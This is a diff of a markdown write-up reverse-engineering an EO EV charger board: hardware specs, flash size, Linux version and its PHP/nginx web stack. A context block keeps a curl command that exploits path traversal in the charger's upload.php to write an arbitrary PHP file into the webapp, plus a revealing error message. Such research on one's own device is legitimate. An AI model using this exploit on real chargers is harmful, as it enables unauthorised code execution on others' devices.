@@ -38,14 +38,14 @@ However, connecting to the onboard WLAN does reveal interesting things, like a w
 # Hardware architecture
 Board runs a Freescale i.MX6ULL at 528MHz, a Cortex-A7 processor.  It has 128MB of RAM, of which around 35MB seems to be reserved, probably for the kernel ramfs image. So the application has at most ~90MB of RAM to play with.  This is even more stripped down than a Pi Zero!
 
-I think it has around 128MB of flash memory, which is a raw mtd block device.
+It has 256MB of flash memory (NAND device marked with firmware version), which is a raw mtd block device.  Approx 192MB is free.
 
 Architecture is armv7l, and it has integer division support (take that, Zynq).
 
-The board is called "Ray".  This is consistent, and referred to the same on the EO charge/power control board as the same.
+The board is called "Ray".  This is consistent throughout the product, and referred to the same on the EO charge/power control board as the same.  Given the references to 'eo' throughout the codebase I am reasonably certain this is an EO product and not from a third party.
 
 # Software architecture
-It's running Linux of a flavour: looks to be a custom build based on 5.4.70.
+It's running Linux of a flavour: looks to be a custom build based on 5.4.70.  Might be a modified Freescale build.
 
 Most of the web interface is based on PHP, and runs under nginx.
 
@@ -72,6 +72,6 @@ I have found in at least one case that the first method for an exploit did not w
 curl -X POST -F "fileName=../../etc/ray-webapp/name_of_target_file.php" -F "afile=@name_of_target_file.php" -H 'Cookie: PHPSESSID=<cookie session id>'  https://10.10.10.1/update/upload.php --insecure -i
 ```
 
-P.S. Thanks to EO for including helpful error messages in their PHP such as 
+P.S. Thanks to EO for including helpful error messages in their PHP scripts, such as 
 
 ```<b>Warning</b>:  fopen(/mnt/update//etc/ray-webapp/test.php): Failed to open stream: No such file or directory in <b>/etc/ray-webapp/update/upload.php</b> on line <b>59</b>```
